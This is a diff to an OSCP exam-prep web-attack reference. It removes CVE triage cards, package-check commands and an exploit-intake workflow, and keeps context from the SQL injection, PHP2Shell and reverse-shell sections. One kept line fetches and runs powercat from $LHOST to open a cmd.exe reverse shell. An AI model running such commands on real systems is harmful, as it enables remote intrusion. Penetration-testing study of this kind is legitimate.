@@ -1,156 +1,6 @@
 <blockquote><p><strong>PRE-EXAM ONLY — external links:</strong> every external link in this file (research PoCs, reverse-shell repos, vendor advisories) is pre-exam research only. Do not fetch code or open these links during the exam. PoC/tool repos below are pinned to a commit checked 29 Nov 2026 where a pin is given; an unpinned link means record the exact commit you tested before the exam.</p></blockquote>
 <h2 id="ref-6-web-application-attacks">6. WEB Application Attacks</h2><p class="tiny">[SHELL:STABLE]</p>
 
-<details id="ref-5-y-v16-cve-context-card">
-<summary>5.4 CVE Context Card — LOCAL/REMOTE + Prerequisites First</summary>
-<div class="refFormatNotes"><p><b>Expected output:</b> Look for a filled card: local or remote, exact version, preconditions, and a yes/no exam verdict.</p><p><b>If it fails:</b> If it fails to prove the exact stack, note the CVE and return to enumeration instead of running the exploit.</p></div>
-<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> A CVE name is not an attack path. Fill this card before giving a version-based exploit serious time.</p>
-<pre class="ref-code"><code class="language-text">CVE:
-COMPONENT / FEATURE:
-
-ACCESS:             LOCAL | REMOTE | ADJACENT | UNKNOWN
-AUTH REQUIRED:      NONE | USER | DOMAIN | ADMIN | UNKNOWN
-PRIVILEGE REQUIRED: NONE | LOW | HIGH | UNKNOWN
-RESULT:             INFO | FILE READ | RCE | EoP | DoS | OTHER
-
-EXACT PRODUCT / EDITION:
-EXACT VERSION / BUILD:
-DISTRO PACKAGE REVISION:
-ARCHITECTURE:
-
-REQUIRED CONFIG / MODULE / SERVICE:
-REQUIRED PORT / NETWORK PATH:
-REQUIRED USER/GROUP/TOKEN/CAPABILITY:
-REQUIRED TRIGGER:
-
-VENDOR ADVISORY CHECKED:
-DISTRO BACKPORT / PATCH CHECKED:
-PUBLIC PoC SOURCE:
-PoC MATCHES TARGET BUILD? YES / NO / UNKNOWN
-
-RELIABILITY: HIGH | MEDIUM | LOW | UNKNOWN
-CRASH / REBOOT / REVERT RISK:
-SAFE VALIDATION COMMAND:
-KILL CONDITION:
-
-PRIORITY:
-HIGH = prerequisites proven + reliable short path
-MED  = one or two cheap prerequisites remain
-LOW  = version/banner only, fragile race, missing component, or unclear trigger</code></pre>
-<p><strong>Canonical card:</strong> this is the one canonical CVE Context Card in the app — use this card as the canonical LOCAL/REMOTE rule. IDs (<code>ref-5-y-v16-cve-context-card</code> etc.) were kept unchanged when the visible numbers were resequenced to 5.4–5.6 (20 Dec 2026 renumbering), so older anchors still resolve. (§5.4–§5.6 here are 03's CVE card / package / intake sections — not §5.1 Searchsploit.)</p>
-<p><strong>Example correction:</strong> <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-26128" target="_blank" rel="noopener noreferrer">CVE-2026-26128 ↗</a> is a <strong>LOCAL</strong> Windows SMB Server elevation-of-privilege issue (CVSS 7.8, improper authentication; an authorized attacker elevates locally) requiring an authorized low-privileged context. Port 445 alone does not make it a remote SMB exploit. Patched <strong>10 Mar 2026</strong> (Patch Tuesday); first fixed builds include <strong>10.0.26100.7979</strong> (Win 11 24H2), <strong>10.0.22631.6783</strong> (Win 11 23H2) and <strong>10.0.17763.8511</strong> (Win 10 1809 / Server 2019). Check: <code>systeminfo | findstr /B /C:"OS Version"</code> and <code>Get-HotFix | Select-Object HotFixID, InstalledOn</code> — a build at/above the fixed build is not vulnerable to the SMB relay path. Caution: the March 2026 patch closes the SMB relay path; the public PoC README reports other relay targets (ADCS web enrollment, MSSQL) as still reachable — treat this as LOCAL-only and verify the exact build, never as a remote SMB RCE.</p>
-</details>
-
-<details id="ref-5-z-v16-package-revision-cheatsheet">
-<summary>5.5 Exact Package Revision Cheatsheet — Beat Backports</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when a banner version looks vulnerable but the distro may have backported the fix.</p><p><b>Needs:</b> exact package name, distro release, and installed revision from the target.</p><p><b>Expected output:</b> Look for the distro changelog or revision suffix showing whether the CVE fix is already present.</p><p><b>If it fails:</b> If it fails to settle it, treat the version as unproven and look for a configuration or credential path.</p></div>
-<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Upstream version strings are frequently misleading on distro targets.</p>
-<pre class="ref-code"><code class="language-bash"># Debian / Ubuntu — exact installed package revision
-dpkg-query -W -f='${Package} ${Version}\n' sudo 2&gt;/dev/null
-dpkg-query -W -f='${Package} ${Version}\n' libc6 2&gt;/dev/null
-dpkg-query -W -f='${Package} ${Version}\n' needrestart 2&gt;/dev/null
-dpkg-query -W -f='${Package} ${Version}\n' 'libblockdev*' udisks2 2&gt;/dev/null || dpkg -l | grep libblockdev   # dpkg-query takes names, not globs — real names: libblockdev2, libblockdev-utils
-apt-cache policy sudo libc6 needrestart udisks2 2&gt;/dev/null
-
-# RPM family — include RELEASE, not only upstream VERSION
-rpm -q sudo glibc PackageKit udisks2 libblockdev 2&gt;/dev/null
-rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' sudo glibc PackageKit udisks2 libblockdev 2&gt;/dev/null
-
-# Kernel / platform
-uname -a
-uname -r
-cat /etc/os-release
-dpkg-query -W "linux-image-$(uname -r)" 2&gt;/dev/null
-rpm -q kernel 2&gt;/dev/null
-
-# Service binaries may differ from package name
-command -v sudo sshd pkexec needrestart 2&gt;/dev/null
-sudo --version 2&gt;/dev/null | head
-sshd -V 2&gt;&amp;1 | head
-
-# Decision rule
-# installed package revision → vendor/distro security advisory → only then PoC</code></pre>
-</details>
-
-<details id="ref-5-w-v16-public-exploit-intake">
-<summary>5.6 Public Exploit Intake — Preserve, Review, Modify, Report</summary>
-<div class="refFormatNotes"><p><b>When to use:</b> Use this when you found a public exploit and before you run any of it.</p><p><b>Needs:</b> the original source, a saved copy, and time to read what it changes on the target.</p><p><b>Expected output:</b> Look for understood arguments, hardcoded values replaced, and a note of what success should print.</p><p><b>If it fails:</b> If it fails review, do not run it; find a cleaner PoC or exploit the bug manually.</p></div>
-<p><span class="v16-ref-tier v16-ref-core">✓ CORE</span> Treat a public PoC as source code you must understand, not a button.</p>
-<pre class="ref-code"><code class="language-text">PUBLIC POC FOUND
-   ↓
-record ORIGINAL URL + commit/version if possible
-   ↓
-preserve exact ORIGINAL file + SHA-256
-   ↓
-create WORKING COPY
-   ↓
-read code for:
-  target/version assumptions
-  hardcoded IP/port/path
-  callback behavior
-  dependencies/runtime
-  destructive actions / cleanup
-  architecture / bad chars / offsets
-   ↓
-identify minimum change required
-   ↓
-run SAFE validation first where possible
-   ↓
-modify working copy only
-   ↓
-preserve DIFF + command used to generate shellcode
-   ↓
-report: source URL + modifications + why they were needed</code></pre>
-<pre class="ref-code"><code class="language-bash"># Self-contained exploit intake — no repository helper required
-mkdir -p ~/oscp/exploits/candidate/{original,working}
-cp ./exploit.py ~/oscp/exploits/candidate/original/exploit.py
-cp ./exploit.py ~/oscp/exploits/candidate/working/exploit.py
-sha256sum ~/oscp/exploits/candidate/original/exploit.py | tee ~/oscp/exploits/candidate/original.sha256
-printf '%s\n' '&lt;actual-PoC-URL&gt;' > ~/oscp/exploits/candidate/source-url.txt   # replace with the REAL PoC URL — never record a placeholder as a source
-
-# Edit only the working copy. Before use/reporting, preserve the exact changes:
-diff -u ~/oscp/exploits/candidate/original/exploit.py \
-        ~/oscp/exploits/candidate/working/exploit.py \
-  | tee ~/oscp/exploits/candidate/modifications.diff</code></pre>
-</details>
-
-<details id="ref-appendix-2026-cve-triage">
-<summary>Appendix B — 2026 CVE triage table (exam checklist vs appendix)</summary>
-<p><strong>Rule (roast #199/#200/#212):</strong> no CVE-2026 row in this file was deleted. Rows that are version-checked below stay in the exam checklist; anything without affected/fixed versions, a date and a CVSS is labelled <strong>UNVERIFIED / triage only</strong> and lives here, not in the checklist. In this file (03) all five CVE-2026 IDs are now version-checked — there are no other CVE-2026 rows in this file. CVE-2026-47288 and CVE-2026-55001 are UNVERIFIED triage rows in §9 — see there, do not start exam time on them.</p>
-<table class="ref-table"><thead><tr><th>CVE</th><th>What / access</th><th>Date</th><th>CVSS</th><th>Affected → fixed</th><th>NVD</th><th>Status</th></tr></thead><tbody>
-<tr><td><strong>CVE-2026-109618</strong> (PHP2Shell)</td><td>PHP core RCE, OOM corruption; REMOTE, unauthenticated</td><td>21 Oct 2026</td><td>4.0: 9.2</td><td>8.2.0–8.2.34, 8.3.0–8.3.35, 8.4.0–8.4.26, 8.5.0–8.5.11 → fixed 8.2.35 / 8.3.36 / 8.4.27 / 8.5.12; 8.1 and earlier EOL, no fix</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-109618" target="_blank" rel="noopener noreferrer">NVD ↗</a></td><td>VERIFIED IDs + fixed versions; exploit chain CONDITIONAL — prove prerequisites, lab first (§6.9A)</td></tr>
-<tr><td><strong>CVE-2026-109619</strong> (PHP2Shell)</td><td>PHP core RCE, stale global state / UAF via session upload progress; REMOTE, unauthenticated</td><td>21 Oct 2026</td><td>4.0: 9.2</td><td>8.2.0–8.2.34, 8.3.0–8.3.35, 8.4.0–8.4.26, 8.5.0–8.5.11 → fixed 8.2.35 / 8.3.36 / 8.4.27 / 8.5.12; 8.1 and earlier EOL, no fix</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-109619" target="_blank" rel="noopener noreferrer">NVD ↗</a></td><td>VERIFIED IDs + fixed versions; exploit chain CONDITIONAL — prove prerequisites, lab first (§6.9A)</td></tr>
-<tr><td><strong>CVE-2026-63030</strong> (wp2shell)</td><td>WordPress REST batch route confusion; REMOTE, unauthenticated (chains with 60137)</td><td>17 Jul 2026</td><td>3.1: 9.8</td><td>WP 6.9.0–6.9.4, 7.0.0–7.0.1 only → fixed 6.9.5 / 7.0.2 (6.8.6 fixes 60137 only)</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-63030" target="_blank" rel="noopener noreferrer">NVD ↗</a></td><td>VERIFIED; CISA KEV 21 Jul 2026</td></tr>
-<tr><td><strong>CVE-2026-60137</strong> (wp2shell)</td><td>WordPress WP_Query SQLi (<code>author__not_in</code>); needs the batch confusion to reach unauthenticated</td><td>17 Jul 2026</td><td>3.1: 5.9 standalone</td><td>WP 6.8.0–6.8.5, 6.9.0–6.9.4, 7.0.0–7.0.1 → fixed 6.8.6 / 6.9.5 / 7.0.2</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-60137" target="_blank" rel="noopener noreferrer">NVD ↗</a></td><td>VERIFIED; dangerous only chained with 63030</td></tr>
-<tr><td><strong>CVE-2026-26128</strong></td><td>Windows SMB Server EoP; LOCAL only, authorized low-priv context required</td><td>10 Mar 2026</td><td>7.8</td><td>All supported Windows builds before Mar 2026 Patch Tuesday → first fixed e.g. 10.0.26100.7979 (Win 11 24H2), 10.0.22631.6783 (23H2), 10.0.17763.8511 (Win 10 1809 / Server 2019); fixed builds incomplete — check MSRC for your branch (Server 2022/2025, Win 11 25H2) before concluding vulnerable/not vulnerable</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-26128" target="_blank" rel="noopener noreferrer">NVD ↗</a></td><td>VERIFIED; LOCAL only — never a remote SMB RCE (§5.4 example)</td></tr>
-</tbody></table>
-<p>Labelling rule for any future CVE row added here: no affected/fixed versions + date + CVSS → mark <strong>UNVERIFIED / triage only</strong> and do not start exam time on it. See the canonical CVE Context Card (§5.4) and the triage workflow in §5.3.</p>
-</details>
-<details id="ref-dec-2026-cve-batch">
-<summary>December 2026 CVE batch — exam triage (added 19 Dec 2026)</summary>
-<p><strong>Remember the triage rule:</strong> could the box predate the CVE, is the exact vulnerable stack proven (not just an open port), are the preconditions in hand, can you understand/modify the exploit — any "no" means note it and move on, four "yes" answers mean test with a 20-minute cap. Every row below is judged by that rule. No weaponised exploit code is copied here — recognition and triage only, links are pre-exam. Where a verified researcher GitHub/vendor PoC exists it is linked; for the other rows no trustworthy public PoC was found — no random repo is linked. PoC code is third-party: read before running, exam rules apply.</p>
-<table class="ref-table"><thead><tr><th>CVE</th><th>What</th><th>Date</th><th>CVSS</th><th>Affected → fixed</th><th>Recognise it in enumeration</th><th>Exam verdict</th><th>Source</th></tr></thead><tbody>
-<tr><td><strong>CVE-2026-145930</strong></td><td>Dirty Wrap (Linux kTLS LPE)</td><td>16 Dec 2026</td><td>7.8</td><td>kernel 4.20–7.4-rc5 → 6.1.195 / 6.6.165 / 6.12.122 / 6.18.68 / 7.3.9 / 7.4-rc6</td><td>local shell + <code>uname -r</code> below fixed; public exploit, root on 6 distro families</td><td>STRONG if you already have a Linux shell: box almost certainly predates fix, stack = kernel version, PoC public and simple. 20-min cap.</td><td><a data-pre-exam-only href="https://seclists.org/oss-sec/2026/q4/1214" target="_blank" rel="noopener noreferrer">Source ↗</a> <a data-pre-exam-only href="https://github.com/AgusNicco/DirtyWrap" target="_blank" rel="noopener noreferrer">PoC GitHub (researcher, full exploit) ↗</a></td></tr>
-<tr><td><strong>CVE-2026-52910</strong></td><td>Linux BPF reuseport LPE (KEV)</td><td>19 Jun 2026, KEV 9 Dec</td><td>7.8</td><td>kernel 4.5 → 5.10.259 / 5.15.210 / 6.1.176 / 6.6.143 / 6.12.94 / 6.18.36 / 7.0.13</td><td>local shell, kernel below fixed; exploited in wild, public container-escape exploit (Ubuntu 24.04)</td><td>STRONG with local shell on old kernel; race/UAF exploit is build-specific — if it crashes twice, move on.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-52910" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-99362</strong></td><td>NFS2ROOT (Linux nfsd pre-auth root)</td><td>19 Nov 2026</td><td>9.8</td><td>kernel 3.16 → 5.10.275 / 5.15.226 / 6.1.193 / 6.6.163 / 6.12.117 / 6.18.61 / 7.3.2</td><td>tcp/2049 open AND NFSv4.1/4.2 offered (rpcinfo/showmount evidence), not just the port</td><td>CONDITIONAL: exact stack hard to prove remotely, exploit kept private (one claimed public repo). Note it, try only if NFS is clearly the intended path.</td><td><a data-pre-exam-only href="https://access.redhat.com/security/cve/cve-2026-99362" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-136270</strong></td><td>glibc OUTPUT_CHARSET setuid LPE</td><td>8 Dec 2026</td><td>7.8</td><td>glibc 2.2–2.44 → distro packages (Ubuntu 24.04: 2.39-0ubuntu8.13; Debian 13: 2.41-12+deb13u6)</td><td>local shell + <code>ldd --version</code> / libc6 package below fixed; setuid binaries present</td><td>NOTE ONLY for now: no public exploit found; do not burn exam time inventing one.</td><td><a data-pre-exam-only href="https://ubuntu.com/security/CVE-2026-136270" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-142748</strong></td><td>NemesIIS (ASP.NET Framework RCE, KEV)</td><td>8 Dec 2026</td><td>9.8</td><td>.NET Framework 3.5 / 4.6.2–4.8.1 on IIS → 8 Dec .NET Framework update + reboot</td><td>IIS + classic ASP.NET evidence (.aspx app, .NET Framework), not just port 80/443; mass-exploited, public PoCs</td><td>STRONG on a Windows/IIS box: pre-auth one-request RCE, stack recognisable, PoC public. Prove ASP.NET first, 20-min cap.</td><td><a data-pre-exam-only href="https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-105519</strong></td><td>IIS Forms-auth path bypass (KEV)</td><td>10 Dec 2026</td><td>8.1</td><td>IIS + ASP.NET Forms authentication / web.config URL rules → 10 Dec out-of-band Windows update</td><td>protected .aspx pages behind Forms login; bypass reaches restricted pages, RCE config-dependent</td><td>CONDITIONAL: only if a Forms-auth app is the visible surface; bypass alone is not a shell.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-105519" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-145705</strong></td><td>IIS2Bleed (HTTP.sys OOB read, KEV)</td><td>8 Dec 2026</td><td>7.5</td><td>HTTP.sys on Win 10 1809+/11, Server 2019–2025, HTTP/2 or HTTP/3 → Dec Windows update</td><td>IIS with HTTP/2 or HTTP/3 actually negotiated; memory leak, not direct RCE</td><td>NOTE ONLY: info leak at best; do not start here unless nothing else exists.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-145705" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-132566</strong></td><td>Windows Kerberos pre-auth RCE</td><td>8 Dec 2026</td><td>9.8</td><td>all supported Windows/Server → Dec cumulative (Server 2022 build 20348.6016, Server 2025 26100.34029)</td><td>DC with 88/tcp+udp open; no public PoC, not exploited, exploitation rated less likely</td><td>NOTE ONLY: huge impact but no PoC you can understand/modify today — that fails the triage rule. Do AD properly.</td><td><a data-pre-exam-only href="https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-132566" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-118148</strong></td><td>SPN-jacking (AD DS EoP)</td><td>10 Nov 2026, PoC 15 Dec</td><td>8.8</td><td>AD DS Server 2016–2025 → Nov cumulative (Server 2025 build 26100.33822)</td><td>needs sMSA in domain + right to create computers/write msDS-HostServiceAccount (delegated, not default quota)</td><td>CONDITIONAL: real PoC, but preconditions are specific — check BloodHound for sMSA + create-computer rights first; absent either, move on.</td><td><a data-pre-exam-only href="https://faradaysec.com/cve-2026-118148-smsa-spn-jacking/" target="_blank" rel="noopener noreferrer">Source ↗</a> <a data-pre-exam-only href="https://github.com/Dannners/CVE-2026-118148_POC" target="_blank" rel="noopener noreferrer">PoC GitHub (researcher, full chain) ↗</a></td></tr>
-<tr><td><strong>CVE-2026-118158 + CVE-2026-132575</strong></td><td>Exchange SE pre-auth RCE x2</td><td>8 Dec 2026</td><td>9.8</td><td>Exchange Server SE → KB5133455 (build 15.02.2562.058) / CU1 KB5133456 (15.02.2956.006)</td><td>OWA/Exchange SE fingerprint + build; 118158 fires via automatic attachment indexing, no user action</td><td>NOTE ONLY unless Exchange SE is proven: no public PoC; an Exchange box in OSCP is usually about creds/OWA, not a 7.8 UAF.</td><td><a data-pre-exam-only href="https://www.circl.lu/pub/tr-108/" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-145693</strong></td><td>Exchange OWA XSS (KEV, exploited)</td><td>6 Dec 2026</td><td>9.3</td><td>Exchange Server SE, any update level → no fix yet, emergency mitigation only</td><td>OWA reachable; needs a victim to view a malicious mail in OWA</td><td>NOT AN EXAM PATH: needs a human victim in the loop. Note and move on.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-145693" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-130196 + CVE-2026-136562</strong></td><td>SharePoint SE pre-auth RCE x2</td><td>8 Dec 2026</td><td>9.8</td><td>SharePoint Server SE → KB5002953, build 16.0.20326.20440</td><td>SharePoint SE fingerprint + build below fixed; deserialization + heap overflow, no PoC, exploitation more likely</td><td>NOTE ONLY: recognise the stack, but with no PoC this fails the understand/modify test today.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-130196" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-97799</strong></td><td>Windows Audio EoP to SYSTEM</td><td>13 Oct 2026, PoC Dec</td><td>7.8</td><td>Windows 11 24H2–26H2 only → builds 26100.9711 / 26200.9711 / 26300.9711 / 28000.3231</td><td>local standard-user shell on Windows 11 (not Server, not Win10) + audio device present; Fortra public PoC</td><td>CONDITIONAL: strong if the box is Windows 11 with a low-priv shell; useless on Server boxes — check OS first.</td><td><a data-pre-exam-only href="https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-97799" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-135352</strong></td><td>MsQuic pre-auth QUIC RCE</td><td>8 Dec 2026</td><td>9.8</td><td>Win11/Server 2022+2025, .NET 10/11 → Dec update; MsQuic 2.5.14 / 2.6.5</td><td>QUIC/HTTP3 actually listening (UDP 443, SMB-over-QUIC); no PoC, not exploited</td><td>NOTE ONLY: OSCP boxes rarely expose QUIC; no PoC fails the triage rule.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-135352" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-140097</strong></td><td>Vite dev-server RCE (KEV)</td><td>10 Nov 2026</td><td>9.1</td><td>Vite 4.0.0–8.3.6 (per branch) → 6.4.6 / 7.3.8 / 8.1.7 / 8.2.5 / 8.3.7</td><td>dev server exposed with --host, usually 5173, Vite fingerprint in page/HMR; production builds safe</td><td>STRONG if 5173/Vite dev fingerprint is real: unauthenticated, exploited, public PoC. A normal production site is not this.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-140097" target="_blank" rel="noopener noreferrer">Source ↗</a> <a data-pre-exam-only href="https://github.com/advisories/GHSA-p4f5-76q4-ffq7" target="_blank" rel="noopener noreferrer">PoC in vendor advisory ↗</a></td></tr>
-<tr><td><strong>CVE-2026-141170</strong></td><td>Magnolia CMS FreeMarker SSTI RCE</td><td>11 Dec 2026</td><td>9.8</td><td>Magnolia 6.2/6.3/6.4 → 6.2.78-sp1 / 6.3.28-sp1 / 6.4.11-sp1</td><td>Magnolia fingerprint + public form or public user registration feeding email rendering</td><td>CONDITIONAL: classic SSTI shape if Magnolia is proven; rare stack in OSCP, prove it before spending time.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-141170" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-150314</strong></td><td>Incus host-root via env injection</td><td>27 Nov 2026 fix, CVE 11 Dec</td><td>9.9</td><td>Incus before 7.7.0 → 7.7.0</td><td>incus-user/restricted client access or OCI image control on the host; family of related flaws fixed in 7.7.0</td><td>CONDITIONAL: only if you land as an incus-user/restricted client; a plain shell without Incus rights is not enough.</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-150314" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-<tr><td><strong>CVE-2026-151113 + CVE-2026-150630</strong></td><td>PHP mod_php UAF RCE x2</td><td>17 Dec 2026</td><td>9.2</td><td>PHP 8.2–8.6 as Apache mod_php → 8.2.37 / 8.3.38 / 8.4.29 / 8.5.14 / 8.6.1</td><td>Apache + mod_php (not PHP-FPM/CGI) + PHP version below fixed; needs ErrorDocument/SSI/virtual() style setup</td><td>NOTE ONLY: non-default setup required and no public exploit; version alone does not prove it. (Dec batch also: 151070 gb18030 SQLi, 128988 shell-escape bypass, 150691 OPcache JIT — all config-dependent, same verdict.)</td><td><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-151113" target="_blank" rel="noopener noreferrer">Source ↗</a></td></tr>
-</tbody></table>
-<p><strong>Rejected:</strong> claimed Netlogon CVE-2026-37149 ("unauthenticated Domain Admin") — only one weak blog source found, no MSRC/NVD/KEV record, and the cited KB is old; it reads as a rewrite of Zerologon (CVE-2020-1472). Do not spend exam time on it. PHP2Shell CVE-2026-109618/109619 are already in the triage table above and §6.9A — not duplicated.</p>
-</details>
 <details id="ref-6-1-web-pentest-methodology-full-checklist">
 <summary>6.1 Web Pentest Methodology (Full Checklist)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when any HTTP/HTTPS service is open and you have no foothold yet.</p><p><b>Needs:</b> target URL, vhost names, and a browser or curl through the exam VPN.</p><p><b>Expected output:</b> Look for mapped pages, parameters, uploads, auth flows, and version fingerprints to route into a specific attack section.</p><p><b>If it fails:</b> If it fails to surface a lead, re-check vhosts, ports, and directory brute force before guessing credentials.</p></div>
@@ -203,8 +53,6 @@ INPUT TESTING:
 #   4) Try host-header / parameter tampering only where the flow supports it (e.g. reset link host) — record, do not assume.
 </code></pre>
 </details>
-
-
 <details id="ref-6-1a-v16-exposed-git-recovery">
 <summary>6.1A Exposed .git Recovery — Source-Assisted Attack Path</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when /.git/ is reachable on a web target.</p><p><b>Needs:</b> read access to .git objects or a dumper tool and local disk space.</p><p><b>Expected output:</b> Look for recovered source, config files, credentials, and commit history naming internal hosts.</p><p><b>If it fails:</b> If it fails because objects are blocked, try individual known paths like .git/config and .git/HEAD only.</p></div>
@@ -399,9 +247,6 @@ EXAM TIME RULE
 Do not spend the exam brute-forcing without evidence. After a short,
 controlled attempt with no new information, return to enumeration.</code></pre>
 </details>
-
-
-
 <details id="ref-6-2-sql-injection-complete-arsenal">
 <summary>6.2 SQL Injection — Complete Arsenal</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when a parameter reaches a database and quotes or boolean tests change the response.</p><p><b>Expected output:</b> Look for error, boolean, or time differences first, then database name, tables, and dumped credentials.</p><p><b>If it fails:</b> If it fails, confirm the injection point manually before sqlmap, and check WAF/encoding differences.</p></div>
@@ -1055,7 +900,6 @@ joomscan --url http://$IP
 # CVE-2019-19609: Authenticated RCE via plugin install — Strapi &lt;3.0.0-beta.17.8, fixed 3.0.0-beta.17.8, published 5 Dec 2019, CWE-78 plugin-name command injection; chain: 18818 reset → admin JWT → 19609 RCE (EDB 50239)
 </code></pre>
 </details>
-
 <details id="ref-6-9a-php2shell-2026">
 <summary>6.9A PHP2Shell 2026 — PHP Core RCE Research (WordPress / Joomla / Drupal / PHP)</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when the stack is PHP-based and version evidence matches the PHP2Shell research.</p><p><b>Expected output:</b> Look for the exact PHP version and SAPI first; success is code execution in the web context.</p><p><b>If it fails:</b> If it fails, the stack is probably patched or not the vulnerable SAPI; note it and move on.</p></div>
@@ -1106,7 +950,6 @@ command -v php &gt;/dev/null &amp;&amp; php --ini
 <p><strong>Reporting and mitigation:</strong> Record the exact web-serving PHP version, SAPI, distro revision, primitive, proof of each prerequisite, PoC source and patch status. Apply the official PHP fixes or distribution backports when released. As a <em>partial interim control</em> if the application permits, administrators may disable <code>session.upload_progress.enabled</code>; also fix LFI/unsafe deserialization and avoid inconsistent session serializers. Disabling upload progress <strong>does not fix separate UAF or deserialization problems</strong>. A <code>PHPSESSID</code> cookie alone is not exploitability evidence.</p>
 <p><strong>OSCP:</strong> Conditional reconnaissance clue, not a default exploitation step. Use the <a href="#ref-5-y-v16-cve-context-card">CVE context gate</a>, <a href="#ref-6-3-lfi-rfi-full-exploitation-chain">LFI section</a>, <a href="#ref-6-11-xxe-idor-xss-deserialization">deserialization section</a> and the current OffSec exam rules.</p>
 </details>
-
 <details id="ref-6-9b-php-reverse-shells">
 <summary>6.9B PHP Reverse Shells — Choose by Target OS</summary>
 <p><code>[WEB:PHP] [WEB:REVERSE-SHELL] [SHELLS]</code></p>
@@ -1118,7 +961,6 @@ command -v php &gt;/dev/null &amp;&amp; php --ini
 <p><strong>Before triggering:</strong> set the listener IP and port in the script (PentestMonkey: <code>$ip</code> / <code>$port</code> at the top; Ivan's: <code>$ip</code> / <code>$port</code>), confirm the target can reach your listener, and use the correct interface/VPN address. Start the listener first (for example, <code>nc -lvnp $LPORT</code>). A successful PHP upload or command execution does not guarantee an outbound connection; check egress filtering and PHP execution permissions.</p>
 <p><strong>OSCP note:</strong> keep the Windows and Linux scripts separate in your notes. Use only on authorized, in-scope targets and follow the current exam rules.</p>
 </details>
-
 <details id="ref-6-9c-windows-netcat-powercat-reverse-shell">
 <summary>6.9C Windows Netcat / Powercat Reverse Shell — Victim-Side Commands</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when you already have Windows command execution and need a shell back.</p><p><b>Needs:</b> a listener on Kali, the target able to reach it, and the binary or script transferred.</p><p><b>Expected output:</b> Look for a connected session running as the service or user context you executed from.</p></div>
@@ -1149,7 +991,6 @@ irm http://$LHOST/powercat.ps1 | iex ; powercat -c $LHOST -p $LPORT -e cmd.exe
 <p><strong>What shell you actually get:</strong> a plain <code>cmd</code> shell, not a Linux-style TTY — no Ctrl+Z, no tab completion. Run the Kali listener under <code>rlwrap</code> for history and arrow keys, or use Penelope as the handler (<a href="#ref-c9-shell-stabilization">C9 Penelope Shell Handler</a>). If you have valid credentials, Evil-WinRM [ERROR:WINRM] is the more stable Windows shell; netcat/powercat is for when you only have command execution. Transfer methods for <code>nc.exe</code> are in <a href="#ref-15-2-download-on-windows-every-method">§15.2 Download on Windows</a> — not repeated here.</p>
 <p><strong>No callback? Check in order:</strong> (1) listener actually running on Kali on that port (<code>ss -lntp</code>); (2) <code>$LHOST</code> is the tun0 IP, not eth0, and the literal IP/port were typed on Windows; (3) victim can reach Kali on that port — egress/firewall filtering; (4) <code>nc.exe</code> really is present at the path used (<code>dir</code> check above); (5) for powercat, AMSI/Defender did not block the script and the victim could reach the Kali HTTP server. Use only on authorized, in-scope targets and follow the current exam rules.</p>
 </details>
-
 <details id="ref-6-10-application-server-attacks">
 <summary>6.10 Application Server Attacks</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when Tomcat, JBoss, WebLogic, or a similar app server manager is exposed.</p><p><b>If it fails:</b> If it fails, check default credentials and exact version first; manager exploits rarely work blind.</p></div>
